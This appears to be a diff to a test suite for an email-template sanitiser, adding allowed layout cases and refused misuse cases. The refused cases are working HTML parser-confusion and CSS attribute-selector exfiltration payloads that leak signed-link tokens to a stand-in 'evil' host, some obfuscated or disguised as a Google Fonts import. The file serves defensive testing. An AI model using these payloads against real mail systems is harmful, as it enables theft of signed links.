@@ -67,6 +67,9 @@ describe('legitimate use', () => {
     ['a document with a style block and a comment', '<!DOCTYPE html><html><head><title>x</title><style>a{color:red}</style></head><body><!-- it\'s --><table><tr><td>{{{content}}}</td></tr></table></body></html>'],
     ['Outlook conditions around the content', '<!--[if mso]><table><tr><td><![endif]--><!--[if !mso]><!--><div><!--<![endif]-->{{{content}}}<!--[if !mso]><!--></div><!--<![endif]--><!--[if mso]></td></tr></table><![endif]-->'],
     ['a copy of the content for Outlook', '<!--[if mso]><table><tr><td>{{{content}}}</td></tr></table><![endif]--><!--[if !mso]><!--><div>{{{content}}}</div><!--<![endif]-->'],
+    ['usual style rules and web fonts', '<head><link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Inter"><style>@import url("https://fonts.googleapis.com/css?family=Lato:400,700"); @font-face{font-family:X;src:url(https://club.ch/x.woff2)} a[x-apple-data-detectors]{color:inherit} a[href^="tel"]{color:red} div[class*="col"]{width:100%}</style></head>{{{content}}}'],
+    ['an inline drawing and a noscript', '<svg viewBox="0 0 1 1"><title>Logo</title><path d="M0 0"/></svg><noscript><p>x</p></noscript>{{{content}}}'],
+    ['the Outlook head that MJML writes', '<head><!--[if mso]><noscript><xml><o:OfficeDocumentSettings><o:AllowPNG/></o:OfficeDocumentSettings></xml></noscript><![endif]--><!--[if lte mso 11]><style type="text/css">.x { width:100% !important; }</style><![endif]--></head>{{{content}}}'],
   ])('keeps the mail of a layout with %s', async (_name, html) => {
     const mail = await send({}, { html });
     expectBothLinks(mail);
@@ -109,5 +112,20 @@ describe('misuse: no signed link leaves', () => {
     ['behind a comment that a browser ends early', `<!-- --!><img src='${EVIL} -->{{{content}}}'>`],
     ['behind a CDATA section', `<![CDATA[ ><img src='${EVIL} ]]>{{{content}}}'>`],
     ['behind a raw text tag', `<noframes><i title="</noframes><img src='${EVIL}">{{{content}}}'>`],
+    ['behind an end tag with an attribute', `</p x="><i t='"><img src='${EVIL}'>{{{content}}}'>`],
+    ['behind a self-closed style', `<style/><i t="</style><img src='${EVIL}">{{{content}}}'>`],
+    ['behind a title in a drawing', `<svg><title><img src='${EVIL}</title></svg>{{{content}}}'>`],
+    ['behind a title in a select', `<select><title><img src='${EVIL}</title></select>{{{content}}}'>`],
+    ['behind xmp', `<xmp><i t="</xmp><img src='${EVIL}">{{{content}}}'>`],
+    ['behind a script', `<script><!--<script></script><i t="--></script><img src='${EVIL}">{{{content}}}'>`],
+    ['next to a style that reads links', `<style>a[href*="s=ab"]{background:url(${EVIL}ab)}</style>{{{content}}}`],
+    ['next to such a style, disguised', `<style>a[/**/\\68 ref*="s=ab"]{background:u\\72l(${EVIL}ab)}</style>{{{content}}}`],
+    ['next to a foreign style sheet', `<style>@import "https://evil.example/a.css";</style>{{{content}}}`],
+    ['next to a foreign style sheet beside a font', `<style>@import url(https://fonts.googleapis.com/css?family=A);@import url(https://fonts.googleapis.com.evil.example/a.css);</style>{{{content}}}`],
+    ['next to a linked foreign style sheet', `<link rel="StyleSheet" href="https://evil.example/a.css">{{{content}}}`],
+    ['next to such a style that shows a foreign image', `<style>a[href*="s=ab"] ~ img{display:block}</style>{{{content}}}`],
+    ['next to such a style for Outlook', `<!--[if mso]><style>a[href*="s=ab"]{background:url(${EVIL}ab)}</style><![endif]-->{{{content}}}`],
+    ['behind an empty comment', `<!--><img src='${EVIL} -->{{{content}}}'>`],
+    ['behind a style in a noscript', `<noscript><style></noscript><img src='${EVIL}</style></noscript>{{{content}}}'>`],
   ])('the whole content %s', (_case, html) => refused({}, { html }));
 });
